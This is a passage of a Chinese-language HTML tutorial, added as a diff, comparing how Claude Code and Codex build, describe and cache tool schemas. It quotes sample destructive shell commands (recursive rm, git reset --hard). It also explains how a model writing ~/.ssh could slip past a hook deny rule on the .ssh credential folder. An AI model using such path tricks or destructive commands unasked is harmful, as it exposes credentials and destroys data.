+// Use compact normalized JSON bytes as a cheap local proxy for the 1k-token
+// schema budget.
+const MAX_COMPACT_TOOL_SCHEMA_BYTES: usize = 5_000;
+const MAX_COMPACT_TOOL_SCHEMA_DEPTH: usize = 3;
+
+fn compact_large_tool_schema(value: &amp;mut JsonValue) {
+    for pass in LARGE_SCHEMA_COMPACTION_PASSES {
+        if compact_schema_fits_budget(value) {
+            break;                       // 够小就停，不再往下狠
+        }
+        pass(value);
+    }
+}
+
+const LARGE_SCHEMA_COMPACTION_PASSES: &amp;[LargeSchemaCompactionPass] = &amp;[
+    strip_schema_descriptions,               // 1) 递归删掉所有 description
+    drop_schema_definitions,                 // 2) 本地 $ref 改写成 {}，再删 $defs
+    collapse_deep_schema_objects_from_root,  // 3) 深度 ≥ 3 的复杂对象整个塌成 {}
+    prune_schema_compositions,               // 4) 带 anyOf/oneOf/allOf 的节点塌成 {}
+];</code></pre>
+
+  <p>读法：<code>LARGE_SCHEMA_COMPACTION_PASSES</code> 是一个<strong>函数指针数组</strong>（<code>&amp;[...]</code> 叫「切片」：一段连续元素的视图，只是指过去看，不拥有数据），<code>for pass in ...</code> 就是挨个取出这四个函数来调。策略是<strong>「先温柔，不够狠再加码」</strong>：先只删描述文字；还超预算就把可复用的类型定义删掉；再不行就把深层嵌套的复杂对象整个抹平；最后连联合类型也塌成空对象。每一步之后重新量字节，够小立刻停手。</p>
+
+  <p>预算是 <strong>5000 字节</strong>，注释说这是「~1k token 的粗略代理」——<em>量字节比调 token 计数 API 便宜太多</em>，这是个很实用的工程折中。可信的内置 schema 走另一条 <code>parse_tool_input_schema_without_compaction</code>（<code>:196</code>），跳过整套。<span class="src">codex-rs/tools/src/json_schema.rs:188-245</span></p>
+
+  <p>CC 那边<em>不做</em> schema 压缩，它的对策是给「描述文字」上硬预算，两种哲学，同一目标——留到后面「省预算的刀」那节一起对比。</p>
+
+  <div class="key">
+    <span class="l">第三站结论 · schema 从哪来</span>
+    <strong>① 自己的 schema，两边都是手写的</strong>——CC 用 Zod 写一遍，白拿类型 + 校验器；CX 干脆一个字段一个字段填出一棵树。<strong>都没有「自动从代码生成」的魔法。</strong><br>
+    <strong>② 第三方（MCP）的 schema 是野的，必须当脏数据处理</strong>：CX 修了一条<em>清洗 → 剪枝 → 递进式有损压缩</em>的流水线，预算 5000 字节；CC 不压缩，改为给描述文字上硬预算。<strong>两条路，同一个目的：不许野 schema 白占你的预算。</strong><br>
+    <strong>③ 这一站埋了两颗雷，第五站引爆</strong>：schema 是<em>运行时拼出来的</em>（多环境会临时长出参数、说明书还在跑 A/B 实验），而 <code>BTreeMap</code>、<code>lazySchema</code> 这些看着不起眼的选择，全是为了让拼出来的字节<em>不要抖</em>。<br><br>
+    <strong>接下来第四站</strong>先把 schema 这件事讲完最后两个问题：<em>工具该切多细、它的说明书该怎么写</em>。<strong>再往后的第五站，就是全页的支点：字节为什么一抖都不能抖。</strong>
+  </div>
+
+  <h2>工具粒度：切多细？这是一道预算题</h2>
+
+  <p>既然每个工具都是常驻税，那「一件事拆成几个工具」就不是审美问题，是花钱问题。两个项目的答案很不一样，而且都自洽。</p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span> 又细又粗：动词级细分 + 元工具兜底</h4>
+      <p><code>src/tools/</code> 下有 <strong>54 个目录</strong>。CRUD 各占一个工具：<code>TaskCreate</code> / <code>TaskGet</code> / <code>TaskList</code> / <code>TaskUpdate</code> / <code>TaskStop</code> 是<strong>五个独立工具</strong>，而不是一个带 <code>action</code> 参数的工具；Cron 也拆成 <code>CronCreate</code>/<code>CronDelete</code>/<code>CronList</code>。文件操作也全是专用工具：Read / Edit / Write / Glob / Grep。</p>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span> 一律粗：给模型一台电脑</h4>
+      <p>没有 <code>read_file</code>/<code>write_file</code>/<code>list_dir</code> 这些工具——<strong>统统走 shell</strong>（<code>exec_command</code>）。文件编辑只有一个 <code>apply_patch</code>。一个工具＝一个完整的语义动作。这跟「给模型一台电脑，而不是一堆 API」的哲学一致。</p>
+    </div>
+  </div>
+
+  <p>CC 为什么要把 CRUD 拆成五个？<strong>因为细粒度是权限和调度的前提。</strong>回想前面契约里那几个字段：<code>isReadOnly</code>、<code>isDestructive</code>、<code>isConcurrencySafe</code>——如果 <code>Task</code> 是一个带 <code>action: "get" | "update"</code> 参数的大工具，这几个判断就得看参数才能给答案，权限规则也没法简单地写成「允许 TaskGet、禁止 TaskUpdate」。拆开之后：<code>TaskGet</code> 天生只读、可并发；<code>TaskUpdate</code> 天生会写。<strong>粒度换来的是语义精确。</strong></p>
+
+  <p>可细粒度直接顶着「负债」——工具一多，schema 就爆。CC 的解法是同时用<strong>元工具（meta-tool）</strong>把「无限多的能力」折叠进<em>一个</em>工具槽位：</p>
+  <ul>
+    <li><code>Skill</code>——所有 slash command / skill，全靠一个 <code>{skill: string}</code> 参数分发（<code>SkillTool.ts:291-299</code>）。100 个 skill 也只占 1 个工具位。</li>
+    <li><code>Agent</code>——所有子代理类型，靠 <code>subagent_type</code> 参数分发。</li>
+    <li><code>ToolSearch</code>——把 N 个 MCP 工具折叠成 1 个（下一节的主角）。</li>
+    <li><code>REPL</code> 更极端：它把 Bash / Read / Edit / Glob / Grep / Agent <em>全部吞进一个 VM</em>（见 <code>REPL_ONLY_TOOLS</code>，<code>tools.ts:314-323</code>）——注意，这在思路上跟 Codex 的 code-mode 是同一个方向。</li>
+  </ul>
+
+  <p><strong>所以 CC 的真实形状是「细 + 粗」的组合拳</strong>：高频核心动作切到最细（换取精确的权限和并发语义），长尾能力全部塞进元工具（换取上下文体积）。</p>
+
+  <div class="note">
+    <strong>如实记录两个不太体面的地方。</strong><br>
+    ① <strong>命名不统一</strong>：CC 的内置工具是 PascalCase（<code>Read</code>、<code>Bash</code>、<code>TodoWrite</code>），但实验工具是 snake_case（<code>discover_skills</code>、<code>send_user_file</code>、<code>terminal_capture</code>、<code>verify_plan_execution</code>、<code>workflow</code>、<code>snip</code>）。<strong>同一份工具清单里两种命名风格并存</strong>，这是明显的一致性缺口（模型看到的正是这份清单）。<br>
+    ② <strong>子代理的工具是白名单制的</strong>：<code>src/constants/tools.ts</code> 里，<code>ALL_AGENT_DISALLOWED_TOOLS</code>（<code>:36-46</code>）禁掉 TaskOutput / EnterPlanMode / Agent / AskUserQuestion 等——<strong>主要是防递归</strong>（子代理再开子代理）；<code>ASYNC_AGENT_ALLOWED_TOOLS</code>（<code>:55-71</code>）只有 15 个；协调者模式（<code>COORDINATOR_MODE_ALLOWED_TOOLS</code>，<code>:107-112</code>）更狠——<strong>只有 Agent / TaskStop / SendMessage / StructuredOutput 四个工具</strong>，一个协调者不该自己动手干活。文件里还留着一段很坦率的 TODO，列出「为什么现在 block、以后想开」。<br>
+    （<em>顺带一提：这跟前面 Codex 给 guardian 审查会话「只发三个工具」是同一条纪律——<strong>按角色裁剪工具集</strong>。工具既是负债，也是权力。</em>）
+  </div>
+
+  <h2>工具的说明书怎么写：这才是真正的 prompt 工程</h2>
+
+  <p>到这里你可能已经意识到：所谓「工具的 description」根本不是给人看的文档注释，<strong>它是每次请求都要付费、且直接决定模型行为的 prompt。</strong>两个项目在这上面的讲究，值得单独看。</p>
+
+  <h3>规律一：大写命令式 + 给理由 + 指路</h3>
+
+  <pre><code>// src/tools/GrepTool/prompt.ts:6-17
+export function getDescription(): string {
+  return `A powerful search tool built on ripgrep
+
+  Usage:
+  - ALWAYS use ${GREP_TOOL_NAME} for search tasks. NEVER invoke \`grep\` or \`rg\` as a ${BASH_TOOL_NAME} command. The ${GREP_TOOL_NAME} tool has been optimized for correct permissions and access.
+  - Supports full regex syntax (e.g., "log.*Error", "function\\s+\\w+")
+  - Filter files with glob parameter (e.g., "*.js", "**/*.tsx") or type parameter (e.g., "js", "py", "rust")
+  - Output modes: "content" shows matching lines, "files_with_matches" shows only file paths (default), "count" shows match counts
+  - Use ${AGENT_TOOL_NAME} tool for open-ended searches requiring multiple rounds
+  - Pattern syntax: Uses ripgrep (not grep) - literal braces need escaping (use \`interface\\{\\}\` to find \`interface{}\` in Go code)
+  - Multiline matching: By default patterns match within single lines only. For cross-line patterns like \`struct \\{[\\s\\S]*?field\`, use \`multiline: true\`
+`
+}</code></pre>
+
+  <p>（这里 <code>` ... `</code> 是 JS 的模板字符串，<code>${X}</code> 是把变量 <code>X</code> 的值插进去——所以工具名是<em>插值进去的常量</em>，不是硬写的字面量。为什么？因为工具名一律定义成常量 <code>export const FILE_READ_TOOL_NAME = 'Read'</code>，注释写明理由：<em>「Use a string constant for tool names to avoid circular dependencies」</em>——用常量而不是直接 import 工具对象，是为了打破循环依赖。）</p>
+
+  <p>四个特征，条条都是可抄的：<strong>① <code>ALWAYS</code>/<code>NEVER</code> 大写命令式</strong>；<strong>② 给理由</strong>（「已经针对权限做过优化」——不解释，模型就会自作主张）；<strong>③ 具体到易错点</strong>（Go 的 <code>interface{}</code> 在 ripgrep 里要转义！）；<strong>④ 指路到别的工具</strong>（开放式搜索请用 Agent）。</p>
+
+  <h3>规律二：一个可选参数的说明里，可以塞 6 个例子</h3>
+
+  <pre><code>// src/tools/BashTool/BashTool.tsx:230-240
+  description: z.string().optional().describe(`Clear, concise description of what this command does in active voice. Never use words like "complex" or "risk" in the description - just describe what it does.
+
+For simple commands (git, npm, standard CLI tools), keep it brief (5-10 words):
+- ls → "List files in current directory"
+- git status → "Show working tree status"
+- npm install → "Install package dependencies"
+
+For commands that are harder to parse at a glance (piped commands, obscure flags, etc.), add enough context to clarify what it does:
+- find . -name "*.tmp" -exec rm {} \\; → "Find and delete all .tmp files recursively"
+- git reset --hard origin/main → "Discard all local changes and match remote main"
+- curl -s url | jq '.data[]' → "Fetch JSON from URL and extract data array elements"`),</code></pre>
+
+  <p><strong>这是 Bash 工具一个<em>可选</em>参数的 <code>.describe()</code>，里面放了 6 个 few-shot 示例。</strong>（few-shot ＝ 给模型几个示范样例，让它照着学。）注意这段文字每次请求都要发一遍——他们认为值这个价。</p>
+
+  <h3>规律三：说明书是运行时拼的，还是 A/B 实验的载体</h3>
+
+  <pre><code>// src/tools/FileReadTool/FileReadTool.ts:347-360
+  async prompt() {
+    const limits = getDefaultFileReadingLimits()
+    const maxSizeInstruction = limits.includeMaxSizeInPrompt
+      ? `. Files larger than ${formatFileSize(limits.maxSizeBytes)} will return an error; use offset and limit for larger files`
+      : ''
+    const offsetInstruction = limits.targetedRangeNudge ? OFFSET_INSTRUCTION_TARGETED : OFFSET_INSTRUCTION_DEFAULT
+    return renderPromptTemplate(pickLineFormatInstruction(), maxSizeInstruction, offsetInstruction)
+  },</code></pre>
+
+  <p>看清楚：<code>OFFSET_INSTRUCTION_DEFAULT</code> vs <code>OFFSET_INSTRUCTION_TARGETED</code>、<code>pickLineFormatInstruction()</code>——<strong>工具的说明书本身是 A/B 实验的载体</strong>（就是前面 note 里讲的那种<em>运行时远程开关</em>：服务器说给你 A 版你就拿 A 版），同一个工具，不同用户拿到的措辞可能不一样，他们在测哪种写法让模型表现更好。（<code>async prompt()</code> 前面那个 <code>async</code> 表示这是个异步函数、返回的是「未来才有的值」。）</p>
+
+  <p><strong>但请立刻意识到一个后果</strong>：既然说明书是运行时拼的、还会被实验开关翻转——那它的<em>字节</em>就是会抖的。而工具块钉在 prompt cache 断点之前……对，这正是下一节要收的账。<strong>「A/B 实验」和「字节稳定」是一对天生的敌人，CC 后面用一把很硬的锁把它们摁住了。</strong></p>
+
+  <p>Codex 那边同样是运行时拼装，花样也不少：</p>
+  <ul>
+    <li><strong>默认值写进 description，不写进 schema</strong>（JSON Schema 的 <code>default</code> 字段根本没用）：<em>"Wait before yielding output. Defaults to 10000 ms; effective range is 250-30000 ms."</em>（<code>shell_spec.rs:48</code>）；<em>"Output token budget. Defaults to 10000 tokens; larger requests may be capped by policy."</em>（<code>:54</code>）。</li>
+    <li><strong>schema 表达不了的约束，写进 description</strong>：<em>"At most one step can be in_progress at a time."</em>（<code>plan_spec.rs:46</code>）——「最多只有一步处于进行中」，这条规则 JSON Schema 表达不了，只能拿话讲。</li>
+    <li><strong>平台条件编译出不同的 description</strong>：Windows 上给 shell 工具塞一整段安全规则（<code>windows_shell_guidance()</code>，<code>shell_spec.rs:402-407</code>：别跨 shell 组合破坏性命令、递归删除前先验证绝对路径、<code>Start-Process</code> 要加 <code>-WindowStyle Hidden</code>）。<strong>description 被当成 prompt 的一部分来承载安全约束。</strong></li>
+    <li><strong>feature 一变，schema 和 description 同步变形</strong>：沙箱权限那个参数，开了 <code>exec_permission_approvals</code> 时 enum 多一个取值、描述也跟着多一句（<code>shell_spec.rs:298-303</code>）。</li>
+  </ul>
+
+  <h3>规律四：动态列表必须有硬预算</h3>
+
+  <p>最考验人的是「要在 description 里列一张动态清单」的场合。CC 的 <code>SkillTool</code> 就得把所有可用 skill 列出来，于是它给自己上了枷锁：</p>
+
+  <pre><code>// src/tools/SkillTool/prompt.ts:20-28
+export const SKILL_BUDGET_CONTEXT_PERCENT = 0.01   // 技能列表最多拿 1% context window
+export const CHARS_PER_TOKEN = 4
+export const DEFAULT_CHAR_BUDGET = 8_000           // Fallback: 1% of 200k × 4
+
+// Per-entry hard cap. The listing is for discovery only — the Skill tool loads
+// full content on invoke, so verbose whenToUse strings waste turn-1 cache_creation
+// tokens without improving match rate.
+export const MAX_LISTING_DESC_CHARS = 250</code></pre>
+
+  <p>注释把道理讲透了：<strong>这个列表只为「发现」而存在</strong>——模型真调用某个 skill 时，Skill 工具会去加载全文。所以在列表里写一大段「什么时候该用我」纯属浪费 turn-1 的缓存创建 token，<em>还不提升匹配率</em>。于是：整个列表 1% context window，每条描述硬砍到 <strong>250 字符</strong>。同理，MCP 工具的 description 上限是 <code>MAX_MCP_DESCRIPTION_LENGTH = 2048</code>，超了截断加 <code>'… [truncated]'</code>（<code>services/mcp/client.ts:218</code>）。</p>
+
+  <p><strong>先给这里的 <code>CHARS_PER_TOKEN = 4</code> 打个预防针</strong>（不然你后面一定会犯嘀咕）：它的意思是「拿字符数估 token 数时，按 <em>4 个字符 ≈ 1 个 token</em> 算」，所以 20 万 token 的 1% ＝ 2000 token ≈ 8000 字符。<strong>本页后面讲 tool search 时，你还会看到一个<em>同名</em>常量 <code>CHARS_PER_TOKEN</code>，值却是 2.5。</strong>那不是笔误、也不是我抄错——那是<em>另一个文件里的另一个常量</em>，估的是另一种文本。到那里我会解释为什么两个数字必须不同。</p>
+
+  <div class="note">
+    <strong>还有一层：system prompt 里有一段「怎么用你的工具」的元指导。</strong><code>getUsingYourToolsSection()</code>（<code>src/constants/prompts.ts:269-317</code>）不属于任何一个工具，但和工具语义强耦合：<br>
+    「<em>Do NOT use Bash to run commands when a relevant dedicated tool is provided. Using dedicated tools allows the user to better understand and review your work. <strong>This is CRITICAL</strong></em>」＋ 一张逐条映射表（读文件→用 Read，别用 <code>cat</code>/<code>head</code>/<code>tail</code>/<code>sed</code>；改文件→用 Edit，别用 <code>sed</code>/<code>awk</code>；建文件→用 Write，别用 heredoc；找文件→用 Glob 别用 <code>find</code>；搜内容→用 Grep 别用 <code>grep</code>/<code>rg</code>）。<br>
+    还有并行调用的指导：「<em>You can call multiple tools in a single response. If you intend to call multiple tools and there are no dependencies between them, make all independent tool calls in parallel.</em>」<br>
+    <strong>为什么要专门写这一段？</strong>因为模型手里<em>同时</em>有 Bash 和 Read 两条路：想看一个文件，它既可以规规矩矩调 Read，也可以图省事，直接 <code>bash cat 文件</code> 一把梭。<strong>对模型来说这两条路效果一样；对你来说差别巨大</strong>——走 Read，harness 能看清它到底读了哪个文件、能按路径做权限判断、能把这次读取结构化地记下来；走 <code>cat</code>，你手里就只剩一个黑乎乎的命令字符串，观测和管控全丢了。<strong>所以你必须明说：读文件请用 Read，别用 <code>cat</code>。</strong><br><br>
+    <strong>但这段话的效力，到此为止。</strong>它能做的只有一件事：<em>提高</em>模型照做的概率。它做不到的是：<em>保证</em>模型照做。哪怕你把 <code>CRITICAL</code> 全大写地写在那里，<strong>system prompt 也只是一句<em>请求</em>，不是一道<em>约束</em></strong>——模型完全可能哪一次就是不听，照样甩你一个 <code>cat</code>。<br><br>
+    <strong>这就是 harness 和「写提示词」的分界线：真正靠得住的从来不是那段话，而是闸门。</strong>模型不听话你也不慌，因为最后一道关卡是权限系统——它拦的是<em>实际要执行的那条命令</em>，不是模型的态度（这一层的完整规则引擎，见下一页 <a href="04-policy-sandbox.html">04 · Policy &amp; Sandbox</a>）。<em>用提示词提高胜率，用闸门兜住底线。</em>
+  </div>
+
+  <div class="key">
+    <span class="l">第四站结论 · 粒度与说明书</span>
+    <strong>① 工具切多细，是一道预算题，不是一道美学题。</strong>每多切一个工具，就多一份常驻的 schema；每把两件事塞进一个工具，就多一段「什么时候该用哪个模式」的说明。<em>两头都要花钱，所以只能按「模型是不是真的分得清」来切。</em><br>
+    <strong>② 工具的 description 不是文档，是 prompt。</strong>它是<em>唯一</em>随每次请求发给模型的使用说明——写法上四条规律：大写命令式 + 给出理由 + 指路（该用谁不该用谁）、一个可选参数里能塞六个例子、说明书是运行时拼出来的（还是 A/B 实验的载体）、动态列表必须有硬预算。<br>
+    <strong>③ 但说明书的效力到此为止：它只能<em>提高</em>模型照做的概率，永远<em>保证</em>不了。</strong>真正兜底的是闸门。<br><br>
+    这一站里已经埋好了下一站的雷：<em>description 是运行时拼的、还在跑 A/B 实验</em>——那它的字节，凭什么稳得住？
+  </div>
+
+  <h2>负债的第二层：字节一抖，缓存全废</h2>
+
+  <p>到这里，「工具是负债」只讲了一半——它占 token 体积。另一半更要命，也是全篇的支点：<strong>工具块钉在缓存断点之前，一个字节都不能抖。</strong></p>
+
+  <p>词汇表里那个 <strong>prompt cache</strong> 现在正式登场。再复述一遍它的脾气：服务端把你请求的<em>前缀</em>那一段的计算结果缓存下来，下次请求前缀完全一样就直接复用、又快又便宜；但它<strong>按字节精确匹配</strong>——从第一个不一样的字节起，往后全部作废、全额重算。而工具块恰恰排在整条请求的最前面（第一张图里那个 <strong>position 2</strong>，甚至在 system prompt 之前），实测约 11K token。CC 的注释把这件事说得最透：</p>
+
+  <pre><code>// src/utils/toolSchemaCache.ts:3-12（原注释）
+// Session-scoped cache of rendered tool schemas. Tool schemas render at server
+// position 2 (before system prompt), so any byte-level change busts the entire
+// ~11K-token tool block AND everything downstream. GrowthBook gate flips
+// (tengu_tool_pear, tengu_fgts), MCP reconnects, or dynamic content in
+// tool.prompt() all cause this churn. Memoizing per-session locks the schema
+// bytes at first render — mid-session GB refreshes no longer bust the cache.
+const TOOL_SCHEMA_CACHE = new Map&lt;string, CachedSchema&gt;()</code></pre>
+
+  <p>翻成大白话：<strong>工具 schema 渲染在最前面，任何字节级变化都会作废整个 ~11K token 的工具块，外加它后面的一切。</strong>而「抖动」的来源多得吓人——<strong>GrowthBook gate（就是前面讲的那种<em>会中途翻转的远程开关</em>，<code>tengu_tool_pear</code>、<code>tengu_fgts</code> 都是开关名）</strong>、MCP 服务器重连、还有<em>上一节刚讲的</em> <code>tool.prompt()</code> 里的 A/B 实验和动态内容……对策就是一把硬锁：<strong>按 session 记忆——首次渲染出来的字节就锁死，后面就算远程配置刷新了（注释里那句 "mid-session GB refreshes"）也不许改。</strong></p>
+
+  <p>顺着这条线看，你会发现两个项目在好几个地方不约而同地做「保序、冻结」：</p>
+
+  <h3>① 装配阶段保序：分区排序，别让 MCP 工具插到内置工具中间</h3>
+
+  <pre><code>// src/tools.ts:354-366（原注释，节选）
+// Sort each partition for prompt-cache stability, keeping built-ins as a
+// contiguous prefix. The server's claude_code_system_cache_policy places a
+// global cache breakpoint after the last prefix-matched built-in tool; a flat
+// sort would interleave MCP tools into built-ins and invalidate all downstream
+// cache keys whenever an MCP tool sorts between existing built-ins. uniqBy
+// preserves insertion order, so built-ins win on name conflict.
+const byName = (a: Tool, b: Tool) =&gt; a.name.localeCompare(b.name)
+return uniqBy([...builtInTools].sort(byName).concat(allowedMcpTools.sort(byName)), 'name')</code></pre>
+
+  <p>想清楚这个陷阱：如果把内置工具和 MCP 工具<em>混在一起</em>整体按名字排序，某个叫 <code>Mem0Search</code> 的 MCP 工具就可能排到内置的 <code>Grep</code> 和 <code>Read</code> <em>中间</em>。它一变（比如 MCP 服务器重连、描述换了），就把缓存断点<em>前面</em>的内置块也搅乱了。所以要<strong>分区排</strong>：内置块整体排好放前面，MCP 块整体排好接在后面——缓存断点就能干净地落在内置块尾部。<code>uniqBy</code> 去重时保留插入顺序，所以同名冲突时内置工具胜出（<strong>一个 MCP 服务器无法冒名顶替掉内置的 <code>Write</code></strong>）。</p>
+
+  <p>Codex 那边靠什么？靠前面讲的 <code>BTreeMap</code>（属性顺序确定）+ <code>merge_into_namespaces()</code>（<code>spec_plan.rs:514-559</code>，把同名 namespace 合并成一个、成员按名字排序）。<strong>拿到的是同一种确定性。</strong></p>
+
+  <h3>② 渲染阶段冻结：首次渲染的字节，锁进 map</h3>
+
+  <p>就是上面那个 <code>TOOL_SCHEMA_CACHE</code>。但它的 <strong>key 选择</strong>里藏着一段血泪：</p>
+
+  <pre><code>// src/utils/api.ts:147-151
+  const cacheKey =
+    'inputJSONSchema' in tool &amp;&amp; tool.inputJSONSchema
+      ? `${tool.name}:${jsonStringify(tool.inputJSONSchema)}`    // ← 带上 schema 内容
+      : tool.name
+  const cache = getToolSchemaCache()
+  let base = cache.get(cacheKey)</code></pre>
+
+  <div class="note">
+    <strong>【语法 · 只讲写法，赶时间可跳过】这里空降了一个新记号：<code>'inputJSONSchema' in tool</code> 里的 <code>in</code>。</strong>它问的是「<em>这个对象身上有没有一个叫 <code>inputJSONSchema</code> 的属性？</em>」——注意，不是问值是不是真，是问<strong>这个键存不存在</strong>。<br><br>
+    <strong>为什么 C++ 里找不到对应？</strong>因为如果 <code>tool</code> 是一个 <code>struct</code>，它有哪些成员在编译期就定死了，「有没有这个成员」根本不是一个运行时问得出来的问题。<strong>但 JS/TS 的对象<em>根本不是 struct</em>：它在运行时就是一张「字符串 → 值」的字典</strong>，字段可以有、可以没有、可以后加。TS 写的那些类型标注，只是<em>编译期的一层壳</em>，跑起来之后什么都不剩。<br><br>
+    <strong>所以最准确的类比是：把 <code>tool</code> 想成一个「字符串 → 值」的字典，那么 <code>'inputJSONSchema' in tool</code> 问的就是「这张字典里有没有 <code>inputJSONSchema</code> 这个键」——C++ 里就是 <code>tool.count("inputJSONSchema") &gt; 0</code>。</strong>（顺带一说：TS 里写 <code>if ('x' in obj)</code> 还有第二个作用——编译器看到这句之后，<em>在这个 if 块里</em>就认为 <code>obj</code> 确实有 <code>x</code> 了，后面 <code>tool.inputJSONSchema</code> 才不会报类型错。这叫类型收窄。）<br><br>
+    整句连起来读：<strong>「如果这个工具身上有 <code>inputJSONSchema</code> 这个键、而且它的值非空，就把 <code>工具名 + schema 内容序列化后的字符串</code> 拼起来当缓存 key；否则只用工具名当 key。」</strong>（<code>?:</code> 三目、<code>` ${} `</code> 模板字符串插值，前面都见过了。）
+  </div>
+
+  <p>为什么 key 不能只用工具名？还记得前面那个「逃生口」<code>StructuredOutput</code> 吗——<strong>它会有多个实例、共享同一个名字 <code>'StructuredOutput'</code>，但每个实例的 schema 由调用方在运行时给，各不相同。</strong>只按名字缓存，第二个实例就会拿到第一个实例的旧 schema。后果写在注释里（<code>api.ts:142-146</code>）：<strong>错误率从 5.4% 飙到 51%（PR#25424）。</strong>一个缓存 key 少写了几个字符，工具调用的正确率掉了十倍。</p>
+
+  <h3>③ 连「观测用的回填」都只许改副本</h3>
+
+  <p>CC 有个字段叫 <code>backfillObservableInput</code>（<code>Tool.ts:474-480</code>）：它把模型给的参数做一些规范化，比如 <code>FileReadTool.ts:388-394</code> 把 <code>~</code> 和相对路径展开成绝对路径——<strong>目的是防止 hook 的白名单被一个 <code>~</code> 绕过去</strong>（你以为你 deny 了 <code>/home/me/.ssh</code>，模型写 <code>~/.ssh</code> 就溜了。<em>hook 是什么？见<a href="#hooks">前面那个 note</a></em>）。</p>
+
+  <p>但注释里给它划了一条死线：<strong>它只作用于 input 的<em>副本</em></strong>，给 SDK stream / transcript / 权限回调 / PreToolUse 和 PostToolUse hook 这些「旁观者」看；<strong>真正要发给 API 的原始 input 永不被改——因为改了就破 prompt cache。</strong>而且它必须是<em>幂等</em>的（跑一次和跑十次结果一样）。</p>
+
+  <div class="key">
+    <span class="l">第五站结论 · 把这条线连起来</span>
+    <strong>「工具 schema 的字节稳定性」是整个工具层设计的第一约束。</strong><br>
+    光是在 CC 的源码里，就能数出<strong>至少 7 个地方</strong>在为这一件事服务。<em>不用背，扫一眼「它们都在防同一件事」就够了：</em>
+  </div>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>#</th><th>哪一处</th><th>它为「字节不许抖」做了什么</th></tr></thead>
+      <tbody>
+        <tr>
+          <td>①</td>
+          <td><code>getAllBaseTools()</code><br><span class="src">tools.ts:190-192</span></td>
+          <td>这个数组必须跟<strong>服务端的跨用户缓存配置</strong>保持同步。注释原话：<em>「This MUST stay in sync with … in order to cache the system prompt across users」</em>。<strong>——改一下这个数组，全网用户的缓存一起失效。</strong></td>
+        </tr>
+        <tr>
+          <td>②</td>
+          <td>分区排序</td>
+          <td>内置工具排成一整块放前面、MCP 工具整块接在后面，<strong>保住「内置前缀」不被 MCP 工具插队搅乱</strong>。</td>
+        </tr>
+        <tr>
+          <td>③</td>
+          <td><code>toolSchemaCache</code></td>
+          <td><strong>会话级冻结</strong>：首次渲染出来的字节就锁死，中途远程开关刷新也不许改。</td>
+        </tr>
+        <tr>
+          <td>④</td>
+          <td><code>zodToJsonSchema</code><br>＋ <code>lazySchema</code></td>
+          <td><code>lazySchema</code> 保证「同一 session 内是同一个对象」，那个按对象身份作 key 的 <code>WeakMap</code> 才命中得了——<strong>命中了，才不会每次重新生成一份可能不一样的 JSON。</strong></td>
+        </tr>
+        <tr>
+          <td>⑤</td>
+          <td><code>backfillObservableInput</code></td>
+          <td>路径规范化<strong>只改副本</strong>，给旁观者（UI / hook / 日志）看；<strong>真正发给 API 的原始 input 永不被改。</strong></td>
+        </tr>
+        <tr>
+          <td>⑥</td>
+          <td>工具<em>结果</em>的替换决策</td>
+          <td>大结果一旦被替换成预览，<strong>那个决策和那串字符就永久冻结、原样重放</strong>（下面「裁剪」一节详讲）。</td>
+        </tr>
+        <tr>
+          <td>⑦</td>
+          <td>缓存破损检测<br><span class="src">claude.ts:1461-1466</span></td>
+          <td>把工具 schema 哈希进快照时，<strong>要排除 <code>defer_loading</code> 的工具</strong>——因为 API 本来就会把它们从 prompt 里剥掉，<em>它们从不参与真实的缓存 key</em>，算进去反而会误报。</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <div class="key">
+    <span class="l">第五站结论（续）· 一句话收住</span>
+    <strong>七处不同的代码，防的是同一件事：让工具块的字节，从第一次渲染出来那一刻起，再也不要变。</strong>——记住这一句，上面那张表忘光也没关系。
+  </div>
+
+  <h2>序列化的最后一公里：上 wire 前再砍一刀</h2>
+
+  <p>工具对象要变成 wire 上的 JSON，CC 走的是 <code>toolToAPISchema()</code>（<code>src/utils/api.ts:119-266</code>）。这个函数除了前面说的冻结和转换，还干了几件「按情况裁字段」的活。这些字段全是 <strong>beta 字段</strong>（还在实验期、非标准的扩展字段）：</p>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>字段</th><th>出处</th><th>什么条件下才加</th></tr></thead>
+      <tbody>
+        <tr>
+          <td><code>strict: true</code></td>
+          <td><code>api.ts:185-192</code></td>
+          <td>远程开关 <code>tengu_tool_pear</code> 打开 ∧ 工具自己声明了 <code>strict</code> ∧ 模型支持结构化输出。<strong>全仓库只有 7 个工具声明 <code>strict: true</code>：Bash / Read / Edit / Write / Grep / TodoWrite / PowerShell</strong></td>
+        </tr>
+        <tr>
+          <td><code>eager_input_streaming: true</code></td>
+          <td><code>api.ts:199-206</code></td>
+          <td>只在直连 Anthropic 官方 API 时才加。注释解释了不加会怎样：<strong>API 会把工具参数<em>整个缓冲完</em>再一次性发过来，遇到大输入（比如写一个长文件）会卡好几分钟</strong>（GH#32742）</td>
+        </tr>
+        <tr>
+          <td><code>defer_loading: true</code></td>
+          <td><code>api.ts:224-226</code></td>
+          <td>每次请求单独算——就是那个「先别把说明书发出去」的字段，下一节的主角</td>
+        </tr>
+        <tr>
+          <td><code>cache_control</code></td>
+          <td><code>api.ts:228-230</code></td>
+          <td>每次请求单独算，告诉服务端「缓存到这里」</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p>但这堆 beta 字段有个现实麻烦：<strong>很多人不是直连官方 API，而是走 LiteLLM / Bedrock 这类代理网关</strong>——这些网关会对不认识的字段直接报错：<code>"Extra inputs are not permitted"</code>。怎么办？CC 的处理是全篇我最喜欢的一个设计：</p>
+
+  <pre><code>// src/utils/api.ts:243-259
+  if (isEnvTruthy(process.env.CLAUDE_CODE_DISABLE_EXPERIMENTAL_BETAS)) {
+    const allowed = new Set(['name', 'description', 'input_schema', 'cache_control'])
+    const stripped = Object.keys(schema).filter(k =&gt; !allowed.has(k))
+    if (stripped.length &gt; 0) {
+      logStripOnce(stripped)
+      return {
+        name: schema.name,
+        description: schema.description,
+        input_schema: schema.input_schema,
+        ...(schema.cache_control &amp;&amp; { cache_control: schema.cache_control }),
+      }
+    }
+  }</code></pre>
+
+  <div class="note">
+    <strong>【语法 · 只讲写法，赶时间可跳过】最后那一行值得单独拆，它是本页最「JS」的一行代码：</strong>
+    <pre><code>...(schema.cache_control &amp;&amp; { cache_control: schema.cache_control }),</code></pre>
